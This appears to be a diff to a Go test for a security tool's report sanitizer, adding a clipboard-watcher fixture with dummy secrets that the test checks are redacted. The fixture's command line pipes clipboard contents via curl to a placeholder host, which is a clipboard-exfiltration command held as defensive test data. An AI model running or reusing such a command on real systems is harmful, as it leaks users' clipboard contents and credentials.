@@ -57,6 +57,12 @@ func TestSanitizeReportCoversCoreHostPostureAndChecks(t *testing.T) {
 					Clients: []string{"com.example.app --token=tcc-secret-value"},
 				}},
 			},
+			Clipboard: model.CoreClipboard{
+				Watchers: []model.ClipboardWatcher{{
+					Process: "sh",
+					CMDLine: "sh -c 'pbpaste | curl -H \"Authorization: Bearer clip-secret-value\" https://x'",
+				}},
+			},
 			Integrity: model.CoreIntegrity{
 				ShellRCHits:   []string{"export API_KEY=rc-secret-value"},
 				Proxies:       []string{"http://alice:proxy-secret-value@proxy.corp:8080"},
@@ -85,6 +91,7 @@ func TestSanitizeReportCoversCoreHostPostureAndChecks(t *testing.T) {
 		rep.Core.Persistence.AuthorizedKeys[0].Comment,
 		rep.Core.Processes.Items[0].CMDLine,
 		rep.Core.Privacy.Grants[0].Clients[0],
+		rep.Core.Clipboard.Watchers[0].CMDLine,
 		rep.Core.Integrity.ShellRCHits[0],
 		rep.Core.Integrity.Proxies[0],
 		rep.Core.Integrity.CustomRootCAs[0],
@@ -98,7 +105,7 @@ func TestSanitizeReportCoversCoreHostPostureAndChecks(t *testing.T) {
 		"sudo-secret-value", "login-secret-value", "sshd-secret-value",
 		"ssh-proxy-secret", "core-secret-value", "out-secret-value",
 		"persist-secret-value", "script-secret-value", "key-secret-value",
-		"proc-secret-value", "tcc-secret-value", "rc-secret-value",
+		"proc-secret-value", "tcc-secret-value", "clip-secret-value", "rc-secret-value",
 		"proxy-secret-value", "ca-secret-value", "profile-secret-value",
 		"check-secret-value", "posture-secret-value", "finding-secret-value",
 		"evidence-secret-value",
